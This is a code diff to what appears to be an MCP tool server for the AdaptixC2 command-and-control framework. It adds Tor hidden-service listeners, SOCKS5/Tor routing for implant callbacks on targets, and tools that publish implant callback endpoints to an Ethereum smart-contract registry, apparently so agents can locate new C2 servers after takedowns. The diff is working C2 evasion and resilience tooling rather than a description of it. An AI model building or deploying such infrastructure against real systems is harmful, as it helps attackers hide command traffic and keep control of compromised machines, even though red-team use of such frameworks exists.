@@ -702,6 +702,9 @@ LISTENER_SCHEMAS = {
             "client_key": {"type": "b64", "desc": "client key for mTLS agents", "example": ""},
             "tcp_banner": {"type": "str", "desc": "banner sent before encryption", "example": "AdaptixC2 server\n"},
             "error_answer": {"type": "str", "desc": "response on connection error", "example": ""},
+            "tor_mode": {"type": "str", "choices": ["managed", "external"], "desc": "expose this listener as a Tor v3 hidden service: 'managed' launches tor on the server (bind is forced to 127.0.0.1 and callback_addresses becomes <onion>:<port_bind>), 'external' reuses onion_host", "example": ""},
+            "tor_binary": {"type": "str", "desc": "tor binary path for tor_mode=managed (default: tor on PATH)", "example": "/usr/bin/tor"},
+            "onion_host": {"type": "str", "desc": "existing 56-character v3 .onion hostname (required for tor_mode=external)", "example": ""},
         },
         "ignored": {"protocol": "internal field set by the extender"},
         "editable": ["callback_addresses", "tcp_banner", "error_answer", "timeout"],
@@ -760,6 +763,9 @@ AGENT_SCHEMAS = {
             "chain_id": {"type": "int", "desc": "chain id", "example": 0},
             "chain_contract": {"type": "str", "desc": "chain contract address", "example": ""},
             "chain_poll_sec": {"type": "int", "desc": "chain poll interval seconds", "example": 60},
+            "tor_enabled": {"type": "bool", "desc": "dial every callback through the SOCKS5 proxy (tor_socks_host:tor_socks_port) instead of connecting directly; implied when the listener uses tor_mode", "example": False},
+            "tor_socks_host": {"type": "str", "desc": "SOCKS5 proxy host on the target (default 127.0.0.1)", "example": "127.0.0.1"},
+            "tor_socks_port": {"type": "int", "min": 1, "max": 65535, "desc": "SOCKS5 proxy port on the target (9050 = tor service, 9150 = Tor Browser)", "example": 9050},
         },
         "example": {"os": "linux", "arch": "amd64", "format": "Exe",
                     "reconn_timeout": "30s", "reconn_count": 5},
@@ -1154,6 +1160,15 @@ def _normalize_listener_config(listener_type, config, callback_from="", merge_ba
             errors.append("ssl=true requires %s" % ", ".join(missing))
     if listener_type == "BeaconHTTP" and data.get("ssl") and not (data.get("ssl_cert") and data.get("ssl_key")):
         warnings.append("ssl=true without ssl_cert/ssl_key; the listener will use its managed certificate")
+    if listener_type == "GopherTCP" and data.get("tor_mode"):
+        tor_mode = str(data["tor_mode"]).strip().lower()
+        if tor_mode not in ("managed", "external"):
+            errors.append("tor_mode must be 'managed' or 'external'")
+        elif tor_mode == "external" and not re.fullmatch(r"[a-z2-7]{56}\.onion", str(data.get("onion_host", "")).strip()):
+            errors.append("tor_mode=external requires onion_host (56-character v3 .onion)")
+        if data.get("ssl"):
+            warnings.append("tor_mode + ssl: agents still need ca_cert/client_cert/client_key; onion traffic is already encrypted in transit")
+
 
     return data, warnings, errors, caller_keys
 
@@ -2699,6 +2714,41 @@ def view_session_notes(agent_id: str = ""):
             with open(path, encoding="utf-8") as fh:
                 chunks.append(f"=== {path} ===\n{fh.read()}")
     return "\n\n".join(chunks) if chunks else "(no session notes yet)"
+
+
+def _chainctl():
+    """Import the sibling chainctl module (no web3.py) lazily."""
+    sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+    import chainctl
+    return chainctl
+
+
+def _rpc_list(rpc_urls: str):
+    return [u.strip() for u in (rpc_urls or "").split(",") if u.strip()] or None
+
+
+@server.tool()
+def chain_info(contract: str, chain_id: int = 11155111, rpc_urls: str = "") -> str:
+    """Read the DomainRegistry v2 state from the chain: endpoints (redundant callback list), legacy domain, enabled, version, owner. chain_id defaults to Sepolia (11155111); rpc_urls is an optional comma-separated RPC list."""
+    try:
+        info = _chainctl().read_registry(contract, chain_id=chain_id or None, rpc_urls=_rpc_list(rpc_urls))
+    except Exception as e:
+        return f"Error: {e}"
+    return json.dumps(info, indent=2)
+
+
+@server.tool()
+def chain_publish(contract: str, endpoints: str, chain_id: int = 11155111, key_env: str = "ETH_OWNER_KEY", rpc_urls: str = "") -> str:
+    """Set the registry's endpoint list (comma separated, max 16, "" clears it so agents fall back to their embedded addresses). If the environment variable named by key_env holds the owner private key the transaction is signed and broadcast; otherwise the calldata is returned for an external wallet to sign. domain is re-synced to the host of endpoints[0] for v1 agents."""
+    eps = [e.strip() for e in (endpoints or "").split(",") if e.strip()]
+    try:
+        res = _chainctl().publish(contract, eps, key=os.environ.get(key_env) or None, chain_id=chain_id or None, rpc_urls=_rpc_list(rpc_urls))
+    except Exception as e:
+        return f"Error: {e}"
+    if res.get("tx_hash"):
+        return f"Published endpoints {eps} to {contract} (chain {res['chain_id']}): tx {res['tx_hash']}"
+    return ("No owner key in env %s; sign and send this from the owner wallet:\n" % key_env
+            + json.dumps({"to": res["to"], "data": res["calldata"], "chain_id": res["chain_id"]}, indent=2))
 
 
 if __name__ == "__main__":
